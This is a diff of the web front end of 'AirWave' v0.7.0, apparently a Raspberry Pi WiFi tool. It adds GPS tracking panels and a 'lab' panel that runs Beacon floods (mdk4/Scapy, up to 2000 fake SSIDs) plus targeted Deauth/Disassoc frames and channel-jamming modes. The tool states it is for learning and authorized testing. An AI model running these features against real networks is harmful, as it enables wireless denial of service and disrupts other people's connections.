+        <input id="probe-ssid" type="text" placeholder="定向 SSID（可选，多个用逗号分隔；留空=广播 Probe）"
+               style="flex:1;min-width:260px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:13px;outline:none;">
+        <button id="probe-btn" class="btn btn-ghost" onclick="startActiveProbe()" style="font-size:13px;">主动 Probe</button>
+        <span id="probe-info" style="font-size:12px;color:var(--text2);"></span>
+      </div>
+      <div class="detail-note" style="margin-top:10px;line-height:1.7;">
+        主动 Probe 会向每个允许主动发射的信道发送 Probe Request，并读取 AP 的 Probe Response。
+        <b>DFS 52–144</b> 在 regulatory 允许时也会发射；可能触发雷达检测或受当地监管限制。
+        <b>no IR / disabled</b> 信道不会发射，仍由普通被动扫描覆盖。
       </div>
       <div id="scan-history" style="display:none; margin-top:16px; padding-top:16px; border-top:1px solid var(--border);">
         <div style="font-size:13px; color:var(--text2); margin-bottom:10px; font-weight:500;">历史扫描记录（点击加载，无需重新扫描）</div>
         <div id="history-list" style="display:flex; flex-direction:column; gap:8px;"></div>
       </div>
     </div>
+    <div class="card" id="probe-card" style="display:none;">
+      <div class="card-title">
+        <span>主动 Probe 结果</span>
+        <span id="probe-count" style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">0 个响应</span>
+      </div>
+      <div id="probe-status" class="status-box status-idle"><span>准备中...</span></div>
+      <div id="probe-summary" style="font-size:12px;color:var(--text2);line-height:1.8;margin-bottom:10px;"></div>
+      <div id="probe-results"></div>
+    </div>
     <div class="card">
-      <div class="card-title">AP 列表</div>
+      <div class="card-title">
+        <span>AP 列表</span>
+        <span id="ap-count-label" style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">0 个</span>
+      </div>
+      <div id="ap-filter-bar" style="display:flex;gap:6px;flex-wrap:wrap;margin:0 0 10px;"></div>
+      <details class="detail-note" style="margin:0 0 10px;">
+        <summary style="cursor:pointer;font-weight:500;">信号刷新与寻源方法</summary>
+        <div style="margin-top:7px;line-height:1.75;">
+          后端每 <b id="ap-refresh-sec">2</b> 秒采样一次，页面每 1 秒刷新；表里的 dBm 是当前采样值，不是实时峰值。
+          <br><b>找发射源：</b>先按“信号”从强到弱排序，走近最强的那台；每走 1–2 米停 3–5 秒，看当前 dBm 是否持续上升；原地转 360°，用身体挡住设备，信号最弱的方向通常背对 AP，最强方向朝向 AP；换 2–3 个点做交叉，别信单次峰值，反射会让热点虚高。5G 衰减快、方向性更强，适合近距寻源；2.4G 反射多，容易误判。
+        </div>
+      </details>
       <div id="ap-list">
         <div class="empty-state">
           <div class="icon">📡</div>
@@ -3360,6 +5111,97 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
     </div>
   </div>
 
+  <!-- GPS / 定位面板 -->
+  <div id="panel-gps" class="panel">
+    <div class="card">
+      <div class="card-title">
+        <span>定位链路</span>
+        <span style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">每 3 秒刷新 · iPhone 优先，超时后自动落到 Android</span>
+      </div>
+      <div id="gps-active-box" style="display:grid;grid-template-columns:minmax(220px,1.2fr) minmax(260px,1fr);gap:14px;align-items:stretch;">
+        <div style="border:1px solid var(--border);border-radius:12px;padding:16px;background:linear-gradient(135deg,rgba(34,211,238,0.10),rgba(59,130,246,0.06));">
+          <div style="display:flex;align-items:center;gap:9px;margin-bottom:12px;">
+            <span id="gps-active-dot" style="width:12px;height:12px;border-radius:50%;background:var(--text3);box-shadow:0 0 0 4px rgba(148,163,184,0.12);display:inline-block;"></span>
+            <b id="gps-active-source" style="font-size:16px;">等待坐标</b>
+            <span id="gps-active-badge" class="badge" style="margin-left:auto;background:rgba(148,163,184,0.16);color:var(--text2);">NO FIX</span>
+          </div>
+          <div id="gps-active-coords" style="font-family:var(--font-code);font-size:22px;line-height:1.35;letter-spacing:-0.02em;">-- , --</div>
+          <div id="gps-active-meta" style="margin-top:10px;font-size:12px;color:var(--text2);line-height:1.8;">尚未收到任何定位数据</div>
+        </div>
+        <div style="border:1px solid var(--border);border-radius:12px;padding:16px;background:var(--bg3);">
+          <div style="font-size:13px;font-weight:600;margin-bottom:10px;">选择与跌落策略</div>
+          <div id="gps-priority" style="display:flex;flex-direction:column;gap:8px;font-size:13px;color:var(--text2);"></div>
+          <div id="gps-mode-buttons" style="display:flex;gap:8px;flex-wrap:wrap;margin-top:12px;"></div>
+          <div id="gps-reason" class="detail-note" style="margin-top:12px;line-height:1.7;"></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-title">
+        <span>上报源状态灯</span>
+        <span style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">绿=采用/新鲜 · 蓝=待命 · 黄=保持或超时 · 灰=未连接</span>
+      </div>
+      <div id="gps-source-grid" style="display:grid;grid-template-columns:repeat(auto-fit,minmax(280px,1fr));gap:12px;"></div>
+    </div>
+
+    <div class="card">
+      <div class="card-title">
+        <span>FTW 观测中心同步</span>
+        <span style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">Pi 负责边缘采集，FTW 负责汇聚、轨迹和扫描批次观测</span>
+      </div>
+      <div id="edge-sync-box" style="display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:12px;">
+        <div style="border:1px solid var(--border);border-radius:12px;padding:13px;background:var(--bg3);">
+          <div style="font-size:12px;color:var(--text3);margin-bottom:8px;">中心链路</div>
+          <div style="display:flex;gap:14px;flex-wrap:wrap;font-size:13px;">
+            <span><i id="edge-lan-dot" style="display:inline-block;width:9px;height:9px;border-radius:50%;background:var(--text3);margin-right:6px;"></i>内网</span>
+            <span><i id="edge-wan-dot" style="display:inline-block;width:9px;height:9px;border-radius:50%;background:var(--text3);margin-right:6px;"></i>外网</span>
+            <span><i id="edge-sync-dot" style="display:inline-block;width:9px;height:9px;border-radius:50%;background:var(--text3);margin-right:6px;"></i><span id="edge-sync-text">同步状态未知</span></span>
+          </div>
+          <div id="edge-sync-meta" style="margin-top:9px;font-size:11px;color:var(--text3);line-height:1.7;">等待 edge agent 上报。</div>
+        </div>
+        <div style="border:1px solid var(--border);border-radius:12px;padding:13px;background:var(--bg3);display:flex;flex-direction:column;gap:9px;justify-content:center;">
+          <div style="font-size:12px;color:var(--text3);">观测页面</div>
+          <div style="display:flex;gap:8px;flex-wrap:wrap;">
+            <a id="edge-lan-link" class="btn btn-sm" target="_blank" rel="noreferrer" style="text-decoration:none;pointer-events:none;opacity:.5;">内网观测中心</a>
+            <a id="edge-wan-link" class="btn btn-sm" target="_blank" rel="noreferrer" style="text-decoration:none;pointer-events:none;opacity:.5;">外网观测中心</a>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-title">
+        <span>最近非周期协议事件</span>
+        <button class="btn btn-ghost btn-sm" onclick="refreshGps()" style="margin-left:auto;">立即刷新</button>
+      </div>
+      <div id="gps-events" style="display:flex;flex-direction:column;gap:7px;"></div>
+      <div class="detail-note" style="margin-top:12px;line-height:1.75;">
+        Android GPSLogger 的 15 秒周期坐标不写入事件流，避免刷屏；这里保留 iPhone OwnTracks 的位置、status、异常报文和来源切换记录。
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-title"><span>局域网设备直报开关</span></div>
+      <div style="display:flex;gap:16px;align-items:flex-start;justify-content:space-between;flex-wrap:wrap;">
+        <div class="detail-note" style="margin:0;max-width:760px;line-height:1.75;">
+          开启后，iPhone/Android 可把下面的 Pi 局域网地址作为上报入口；FTW 链路健康时实时转发到中心，FTW 不可达时先写入 Pi，恢复后自动补传。关闭后 Pi 拒绝设备直接 POST，只从 FTW 拉取中心快照。
+        </div>
+        <label style="display:inline-flex;align-items:center;gap:9px;font-size:13px;font-weight:700;cursor:pointer;user-select:none;">
+          <input id="direct-ingest-toggle" type="checkbox" checked onchange="setDirectIngest(this.checked)" style="width:18px;height:18px;accent-color:#22d3ee;cursor:pointer;" />
+          <span id="direct-ingest-label">开启</span>
+        </label>
+      </div>
+      <div id="gps-endpoint-box" style="margin-top:12px;font-family:var(--font-code);font-size:13px;background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:11px 12px;word-break:break-all;">
+        POST <span id="gps-endpoint">http://&lt;Pi-IP&gt;:8000/api/location</span>
+      </div>
+      <div id="direct-ingest-msg" class="detail-note" style="margin-top:8px;color:var(--text3);"></div>
+      <div class="detail-note" style="margin-top:10px;line-height:1.75;">
+        当前为可信内网 HTTP 明文配置；外网设备应直接使用 FTW HTTPS 入口，不能把 Pi 的 8000 端口直接映射到公网。手机地图上的本地位置持续刷新，也不代表 App 正在向服务端发布坐标；OwnTracks 会按监控模式、位移阈值和时间间隔触发上报。
+      </div>
+    </div>
+  </div>
+
   <!-- 资产面板 -->
   <div id="panel-assets" class="panel">
     <div class="card">
@@ -3377,6 +5219,180 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
           <div>暂无资产文件，攻击成功后自动归档</div>
         </div>
       </div>
+    </div>
+  </div>
+
+  <!-- 实验室面板 -->
+  <div id="panel-lab" class="panel">
+    <div class="card">
+      <div class="card-title">
+        <span>实验室 · 能力卡片</span>
+        <span style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">选择一项能力进入独立操作界面</span>
+      </div>
+      <div style="font-size:12px;color:var(--text2);line-height:1.7;margin-bottom:12px;">
+        每张卡片对应一种无凭据能力。卡片上标注功能、目标要求和实现状态；点击后只显示该能力需要的参数、按钮和结果面板。参数名悬停可查看取值建议与限制；Beacon Flood 不需要目标 AP。
+      </div>
+      <div id="lab-cards" style="display:grid;grid-template-columns:repeat(auto-fill,minmax(240px,1fr));gap:12px;"></div>
+    </div>
+
+    <div id="lab-detail" class="card" style="display:none;">
+      <div class="card-title">
+        <button class="btn btn-ghost btn-sm" onclick="closeLabDetail()" style="margin-right:8px;" title="返回能力卡片列表；检测运行中不可返回">← 返回能力列表</button>
+        <span id="lab-detail-title">能力</span>
+        <span id="lab-detail-state" style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;"></span>
+      </div>
+      <div id="lab-detail-desc" class="detail-note" style="line-height:1.75;"></div>
+      <div id="lab-detail-meta" style="font-size:12px;color:var(--text2);line-height:1.8;margin-top:8px;"></div>
+
+      <div style="display:flex;gap:10px;align-items:flex-end;flex-wrap:wrap;margin-top:14px;">
+        <div id="lab-field-target" style="flex:1;min-width:280px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="从扫描结果选择目标 AP，用于自动带出 BSSID、信道和 SSID。Deauth/Disassoc 等定向帧必须选；Beacon Flood 不需要目标 AP。">目标 AP</span> <span id="lab-target-req" style="font-size:11px;color:#f87171;">必选</span></div>
+          <select id="lab-target" onchange="onLabTargetChange()" style="width:100%;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:13px;" title="目标 AP；Beacon Flood 不需要此项">
+            <option value="">先扫描，或手动选择 AP</option>
+          </select>
+        </div>
+        <div id="lab-field-assess-engine" style="display:none;min-width:220px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="长帧 1Mbps + pcap_inject 是当前 MT7612U 实测发射率最高的模式；CTS/RTS 依赖目标设备遵守 NAV，本实验室 AP 未响应 NAV；Beacon 只用于对比。">压制方式</span></div>
+          <select id="lab-assess-engine" style="width:100%;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 10px;font-size:12px;" title="选择占空比压制方式">
+            <option value="data" selected>长帧 1Mbps（最高占空）</option>
+            <option value="cts">CTS-NAV</option>
+            <option value="rts">RTS-NAV（打目标 AP）</option>
+            <option value="mdk4">Beacon Flood（对比）</option>
+          </select>
+        </div>
+        <div id="lab-field-assess-bssid" style="display:none;flex:1;min-width:280px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="同信道评估的目标 AP BSSID。可手动填写扫描列表里没有的 AP；留空则只统计该信道的 Beacon，不做 AP 存活判定。">评估目标 BSSID</span> <span style="font-size:11px;color:var(--text3);">可选 / 可手填</span></div>
+          <input id="lab-assess-bssid" type="text" placeholder="如 9C:9D:7E:7D:70:E3；留空只统计信道" style="width:100%;box-sizing:border-box;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:13px;" title="目标 AP BSSID，可手填">
+        </div>
+        <div id="lab-field-sta" style="min-width:230px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="从目标 AP 的关联客户端里选择；广播帧可留空。Deauth、Disassoc、CSA Action、BAR/BA 等定向帧建议指定 STA。">目标 STA</span> <span id="lab-sta-req" style="font-size:11px;color:var(--text3);">可选</span></div>
+          <select id="lab-sta" style="width:230px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:12px;" title="目标客户端 MAC；留空表示广播">
+            <option value="">广播（留空）</option>
+          </select>
+        </div>
+        <div id="lab-field-ssid" style="flex:1;min-width:240px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="留空时使用目标 AP 的 SSID；填了就用这里覆盖。Beacon Flood 使用下方独立的 SSID 列表。">SSID</span></div>
+          <input id="lab-ssid" type="text" placeholder="留空使用目标 AP 的 SSID" style="width:100%;box-sizing:border-box;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:13px;" title="留空使用目标 AP 的 SSID">
+        </div>
+        <div id="lab-field-channel" style="min-width:220px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="单射频一次只能在一个信道发射。选择“随机信道”时每次启动随机选一个非 DFS 信道；不是所有信道同时发射。2.4G 建议 1 / 6 / 11；5G 非 DFS 36 / 40 / 44 / 48 / 149 / 153 / 157 / 161 / 165。">信道</span></div>
+          <div style="display:flex;gap:7px;align-items:center;">
+            <select id="lab-channel" style="width:108px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 10px;font-size:13px;" title="选择注入信道" onchange="clearFloodPreset()">
+              <option value="6">CH6</option>
+            </select>
+            <button type="button" id="lab-dfs-toggle" class="flood-preset" onclick="toggleLabDfs()" title="打开后信道列表包含 52–64、100–144 的 DFS 信道">DFS 52–144 · 开</button>
+          </div>
+          <div id="lab-channel-hint" style="font-size:11px;color:var(--text3);margin-top:5px;line-height:1.5;">2.4G：1 / 6 / 11 · 5G：36 / 149</div>
+        </div>
+        <div id="lab-field-seconds" style="min-width:100px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="客户端需要跨多轮扫描才能缓存全部伪造 AP。默认 300 秒；可手动输入 5–3600 秒，长任务建议用下方的停止按钮结束。">持续</span></div>
+          <input id="lab-seconds" type="number" min="5" max="3600" value="300" style="width:88px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 10px;font-size:13px;" title="5–3600 秒；默认 300 秒" oninput="clearFloodPreset()"> 秒
+        </div>
+      </div>
+
+      <div id="lab-field-flood" style="display:none;margin-top:12px;padding:12px;border:1px solid var(--border);border-radius:8px;background:var(--bg3);">
+        <div style="margin-bottom:11px;">
+          <div style="font-size:12px;color:var(--text2);margin-bottom:7px;"><span class="lab-tip" data-tip="点击场景预设会一次性填入 SSID 列表、信道、发送速率、随机 BSSID 和持续时间；填入后仍可手动修改。默认使用“压力 · 2.4G · 500”，可在上方切换轻量场景。">场景预设</span></div>
+          <div id="lab-flood-presets" style="display:flex;gap:8px;flex-wrap:wrap;"></div>
+          <div id="lab-flood-preset-hint" style="font-size:11px;color:var(--text3);margin-top:7px;line-height:1.6;">选择场景后自动填入参数；也可以直接编辑下方字段。</div>
+        </div>
+        <div style="display:flex;gap:12px;align-items:flex-end;flex-wrap:wrap;margin-bottom:12px;padding:10px;border:1px solid var(--border);border-radius:8px;background:var(--bg2);">
+          <div style="min-width:120px;">
+            <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="生成 1–2000 个不重复的随机 WiFi 名称；每次点击重新生成。也可点右侧“公开库 SSID”导入真实采样名称。">SSID 数量</span></div>
+            <input id="lab-random-count" type="number" min="1" max="2000" value="500" style="width:104px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 10px;font-size:13px;" title="生成 1–2000 个随机 SSID">
+            <div style="display:flex;gap:5px;margin-top:5px;">
+              <button type="button" class="flood-preset" onclick="setFloodCount(300)" title="载入 300 个公开库 SSID">300</button>
+              <button type="button" class="flood-preset" onclick="setFloodCount(500)" title="载入 500 个公开库 SSID">500</button>
+              <button type="button" class="flood-preset" onclick="setFloodCount(1000)" title="载入 1000 个公开库 SSID">1000</button>
+            </div>
+          </div>
+          <button type="button" class="btn" onclick="generateRandomSSIDsFromUI()" style="padding:9px 14px;" title="按上面的数量重新生成一批随机 WiFi 名称">生成随机 SSID</button>
+          <button type="button" class="btn" id="lab-public-ssids" onclick="loadPublicSSIDs(false)" style="padding:9px 14px;" title="从随包携带的公开 WiFi 数据集导入真实 SSID（WiGLE / Kaggle）">公开库 SSID</button>
+          <button type="button" class="btn" id="lab-import-real" onclick="importRealSSIDs(false)" style="padding:9px 14px;" title="从本机历史扫描和当前扫描结果里导入 SSID">本机扫描 SSID</button>
+          <div style="min-width:170px;">
+            <div style="font-size:12px;color:var(--text2);margin-bottom:5px;">持续时间快捷</div>
+            <div style="display:flex;gap:6px;">
+              <button type="button" class="flood-preset" onclick="setFloodDuration(30)" title="发送 30 秒">30s</button>
+              <button type="button" class="flood-preset" onclick="setFloodDuration(60)" title="发送 60 秒">60s</button>
+              <button type="button" class="flood-preset" onclick="setFloodDuration(120)" title="发送 120 秒">120s</button>
+              <button type="button" class="flood-preset" onclick="setFloodDuration(300)" title="发送 300 秒">300s</button>
+              <button type="button" class="flood-preset" onclick="setFloodDuration(600)" title="发送 600 秒">600s</button>
+            </div>
+          </div>
+          <div id="lab-random-hint" style="font-size:11px;color:var(--text3);line-height:1.5;flex:1;min-width:240px;">默认从公开 WiFi 数据集（WiGLE / Kaggle）导入真实 SSID；也可导入本机扫描结果或生成随机名称。</div>
+        </div>
+        <div style="display:flex;gap:12px;align-items:flex-end;flex-wrap:wrap;margin-bottom:12px;">
+          <div style="min-width:260px;">
+            <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="Scapy：应用内构造并逐帧统计，BSSID 每个 SSID 固定，适合精确核对帧内容和发送计数。mdk4：调用系统 mdk4 的 Beacon Flood 引擎，BSSID 逐包变化、发送速率更接近真实攻击工具，适合验证客户端列表可见性。两种引擎都写在同一个 wlan1mon 空口。">发送引擎</span></div>
+            <select id="lab-flood-engine" style="min-width:250px;background:var(--bg2);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:13px;" title="Scapy：固定 BSSID、可逐帧核对；mdk4：系统 mdk4 引擎、BSSID 逐包变化">
+              <option value="scapy">Scapy（应用内构造，固定 BSSID）</option>
+              <option value="mdk4" selected>mdk4（系统引擎，逐包随机 BSSID）</option>
+            </select>
+            <div style="font-size:11px;color:var(--text3);margin-top:5px;line-height:1.5;">Scapy 可逐帧核对；mdk4 更接近真实工具行为</div>
+          </div>
+        </div>
+        <div style="display:flex;gap:12px;align-items:flex-end;flex-wrap:wrap;">
+          <div style="flex:1;min-width:300px;">
+            <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="每行一个，或用逗号分隔。500 个 SSID 约 20 秒能让外部扫描器累积到 280+ 个；1000 个适合长时间压制。">SSID 列表</span></div>
+            <textarea id="lab-flood-ssids" rows="6" placeholder="FreeWiFi,Airport_WiFi,AirWave-Lab" style="width:100%;box-sizing:border-box;background:var(--bg2);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 11px;font-size:13px;resize:vertical;" title="逗号或换行分隔的 SSID 列表；默认 500 个公开库真实名称，建议 300–1000 个" oninput="clearFloodPreset()"></textarea>
+          </div>
+          <div style="min-width:210px;">
+            <div style="font-size:12px;color:var(--text2);margin-bottom:5px;"><span class="lab-tip" data-tip="Scapy 复用 L2 socket 后实测约 210 fps；mdk4 实测约 300–800 fps。建议 800–1000 帧/秒，设得过高只会增加排队和丢帧。">发送速率</span></div>
+            <input id="lab-flood-rate" type="number" min="10" max="1000" value="1000" style="width:92px;background:var(--bg2);border:1px solid var(--border);color:var(--text);border-radius:8px;padding:9px 10px;font-size:13px;" title="建议 800–1000 帧/秒；Scapy 实测约 210 fps，mdk4 实测约 370–800 fps（以实际 fps 为准）" oninput="clearFloodPreset()"> 帧/秒
+            <div style="font-size:11px;color:var(--text3);margin-top:5px;line-height:1.5;">建议 800–1000；Scapy 实测 210 fps，mdk4 实测 300–800 fps</div>
+          </div>
+          <label style="display:flex;align-items:center;gap:7px;font-size:13px;color:var(--text2);padding-bottom:9px;cursor:pointer;" title="勾选后每帧生成不同的 02:xx:xx:xx:xx:xx 本地管理地址">
+            <input id="lab-flood-random" type="checkbox" checked style="width:16px;height:16px;accent-color:var(--accent);cursor:pointer;" onchange="clearFloodPreset()">
+            <span class="lab-tip" data-tip="勾选后每个 Beacon 使用不同的本地管理 BSSID（02:xx:xx:xx:xx:xx）；关闭则使用目标 AP 的 BSSID，未选目标 AP 时用固定 02:00:00:00:00:01。">随机 BSSID</span>
+          </label>
+        </div>
+      </div>
+
+      <div style="display:flex;gap:12px;align-items:center;flex-wrap:wrap;margin-top:14px;">
+        <button id="lab-btn" class="btn btn-primary" onclick="startLab()" title="开始当前能力；运行中会锁定按钮，结束后查看实时计数和结果评估">开始检测</button>
+        <button id="lab-stop-btn" class="btn" onclick="stopLab()" style="display:none;" title="停止当前实验室任务，保留已发送计数和样本">停止</button>
+        <span id="lab-detail-hint" style="font-size:12px;color:var(--text3);"></span>
+      </div>
+
+      <div id="lab-status" class="status-box status-idle" style="margin-top:12px;"><span>选择能力后开始</span></div>
+      <div id="lab-progress-wrap" style="display:none;height:6px;background:var(--bg3);border-radius:999px;overflow:hidden;margin-top:10px;">
+        <div id="lab-progress-bar" style="height:100%;width:0%;background:linear-gradient(90deg,#22d3ee,#3b82f6);transition:width .3s;"></div>
+      </div>
+      <div id="lab-summary" style="font-size:12px;color:var(--text2);line-height:1.9;margin-top:10px;"></div>
+      <div id="lab-assessment" style="margin-top:10px;"></div>
+      <div id="lab-frames" style="margin-top:10px;"></div>
+      <div id="lab-events" style="margin-top:10px;"></div>
+      <div id="lab-txlog" style="margin-top:10px;"></div>
+      <div id="lab-responses" style="margin-top:10px;"></div>
+    </div>
+    <div class="card">
+      <div class="card-title">无凭据能力矩阵</div>
+      <div id="lab-matrix"></div>
+    </div>
+    <div class="card">
+      <div class="card-title">
+        <span>PHY 带宽测试 · F05 / F06</span>
+        <span style="margin-left:auto;font-size:12px;color:var(--text2);font-weight:normal;">实测 width / center / pps</span>
+      </div>
+      <div class="detail-note" style="line-height:1.75;">
+        依次把 monitor 切到 HT20、HT40、VHT20、VHT40、VHT80，读回 <code>iw dev info</code> 的真实宽度和中心频率，再发固定数量 Probe Request，记录发送成功率、pps 和 raw Mbps。
+        这组数据证明本机 MT7612U 的射频宽度和发射链路；端到端 TCP 吞吐还需要 AP+STA 关联后跑 iperf3。
+        测试会临时占用 <code>wlan1mon</code>，结束后自动恢复到测试前信道，扫描/注入期间不能运行。
+      </div>
+      <div id="radar-lab" style="font-size:12px;color:var(--text2);line-height:1.7;margin-top:10px;">雷达检测：读取中…</div>
+      <div style="display:flex;gap:10px;align-items:center;flex-wrap:wrap;margin-top:12px;">
+        <label style="font-size:12px;color:var(--text2);">信道
+          <input id="phy-channel" type="number" min="1" max="196" value="36" style="width:70px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:6px;padding:7px 8px;margin:0 4px;">
+        </label>
+        <label style="font-size:12px;color:var(--text2);">每模式帧数
+          <input id="phy-frames" type="number" min="50" max="2000" value="300" style="width:78px;background:var(--bg3);border:1px solid var(--border);color:var(--text);border-radius:6px;padding:7px 8px;margin:0 4px;">
+        </label>
+        <button id="phy-btn" class="btn btn-primary" onclick="startPhyTest()" title="依次切换 HT20/HT40/VHT20/VHT40/VHT80，读回实际带宽和中心频率，并发送固定帧数；运行中不可重复启动">开始 PHY 测试</button>
+        <span style="font-size:12px;color:var(--text2);">默认 CH36；建议 5G 非 DFS 信道</span>
+      </div>
+      <div id="phy-status" class="status-box status-idle" style="margin-top:12px;"><span>尚未运行</span></div>
+      <div id="phy-summary" style="font-size:12px;color:var(--text2);line-height:1.9;margin-top:10px;"></div>
+      <div id="phy-results" style="margin-top:10px;"></div>
     </div>
   </div>
 
@@ -3590,6 +5606,14 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
           <input id="cfg-port" type="number" value="22">
         </div>
         <div class="form-group">
+          <label>备用主机（公网 DNAT 兜底，可留空）</label>
+          <input id="cfg-host-alt" placeholder="ftp.example.com">
+        </div>
+        <div class="form-group">
+          <label>备用端口</label>
+          <input id="cfg-port-alt" type="number" value="6666">
+        </div>
+        <div class="form-group">
           <label>Windows 用户名</label>
           <input id="cfg-user" placeholder="Administrator">
         </div>
@@ -3705,7 +5729,7 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
     <div class="card">
       <div class="card-title"><span>关于 AirWave</span></div>
       <div style="font-size:14px; line-height:2.2;">
-        <div>版本：<span style="color:var(--accent); font-family:var(--font-code);">v0.6.10</span></div>
+        <div>版本：<span style="color:var(--accent); font-family:var(--font-code);">v0.7.0</span></div>
         <div>邮箱：<a href="mailto:806414615@qq.com" style="color:var(--accent); text-decoration:none;">806414615@qq.com</a></div>
         <div>网站：<a href="https://github.com/proapgandistic/AirWave" target="_blank" style="color:var(--accent); text-decoration:none;">https://github.com/proapgandistic/AirWave</a></div>
         <div>相关项目：<a href="https://github.com/proapgandistic/PiSubGhz" target="_blank" style="color:var(--accent); text-decoration:none;">PiSubGhz</a>（树莓派 Sub-GHz 工具）</div>
@@ -3733,7 +5757,7 @@ button, .tab, .btn, .btn-sm { touch-action: manipulation; -webkit-user-select: n
   </div>
 </div>
 
-<div class="footer">AirWave v0.6.10 · 仅供学习与授权测试使用</div>
+<div class="footer">AirWave v0.7.0 · 仅供学习与授权测试使用</div>
 
 <script>
 let currentTarget = null;
@@ -3743,7 +5767,10 @@ let sortField = 'power';
 let sortDir = 'desc';
 let openDetailBssid = null;
 let lastSortedBssids = [];
+let apFilter = 'all';
+let lastScanAps = [];
 let attackPoller = null;
+let probePoller = null;
 
 function switchTab(name) {
   document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
@@ -3753,8 +5780,344 @@ function switchTab(name) {
   if (name === 'known') loadKnown();
   if (name === 'library') loadLibrary();
   if (name === 'assets') loadAssets();
+  if (name === 'gps') refreshGps();
+  if (name === 'lab') loadLab();
+  if (name === 'scan') resumeScanIfRunning();
+  if (name === 'lab' || name === 'scan') refreshRadar();
   if (name === 'config') loadConfig();
 }
+
+// ---- GPS / 定位来源状态 ----
+function gpsEsc(v) {
+  return String(v === null || v === undefined ? '' : v)
+    .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;').replace(/'/g, '&#39;');
+}
+
+function gpsAge(sec) {
+  if (sec === null || sec === undefined || Number.isNaN(Number(sec))) return '无时间';
+  const s = Math.max(0, Math.floor(Number(sec)));
+  if (s < 60) return s + ' 秒前';
+  if (s < 3600) return Math.floor(s / 60) + ' 分 ' + (s % 60) + ' 秒前';
+  return Math.floor(s / 3600) + ' 小时 ' + Math.floor((s % 3600) / 60) + ' 分前';
+}
+
+function gpsDotColor(status) {
+  return ({
+    active_live: '#22c55e',
+    active_holding: '#f59e0b',
+    active_stale: '#f97316',
+    standby: '#38bdf8',
+    stale: '#f59e0b',
+    waiting_location: '#facc15',
+    offline: '#64748b',
+    never: '#475569'
+  })[status] || '#64748b';
+}
+
+function gpsCoord(lat, lon) {
+  if (lat === null || lat === undefined || lon === null || lon === undefined) return '等待有效坐标';
+  return Number(lat).toFixed(6) + '°, ' + Number(lon).toFixed(6) + '°';
+}
+
+function gpsShortId(id) {
+  id = String(id || '');
+  return id.length > 13 ? id.slice(0, 8) + '…' : id;
+}
+
+function gpsEventText(e) {
+  if (e.kind === 'location') {
+    return '<b>' + gpsEsc(e.source) + '</b> 坐标 ' + gpsCoord(e.lat, e.lon) +
+      '，精度 ' + (e.accuracy === null || e.accuracy === undefined ? '—' : Math.round(e.accuracy) + 'm') +
+      (e.trigger ? '，触发 <code>' + gpsEsc(e.trigger) + '</code>' : '') +
+      (e.monitoring_mode !== null && e.monitoring_mode !== undefined && e.monitoring_mode !== '' ? '，模式 m=' + gpsEsc(e.monitoring_mode) : '') +
+      (e.active_source ? '；选用 <b>' + gpsEsc(e.active_source) + '</b>' : '');
+  }
+  if (e.kind === 'ignored_protocol_message') {
+    return '<b>' + gpsEsc(e.protocol || 'owntracks') + '</b> 协议消息 <code>' + gpsEsc(e.msg_type || '') + '</code> 已确认，不需要坐标。';
+  }
+  if (e.kind === 'unaccepted_owntracks_message') {
+    return '<span style="color:#fbbf24;">未识别消息</span> <code>' + gpsEsc(e.msg_type || '') + '</code>：' + gpsEsc(e.error || '');
+  }
+  return gpsEsc(e.kind || 'event');
+}
+
+async function refreshGpsEvents() {
+  const box = document.getElementById('gps-events');
+  if (!box) return;
+  try {
+    const d = await (await fetch('/api/location/events?limit=18', {cache: 'no-store'})).json();
+    const events = d.events || [];
+    if (!events.length) {
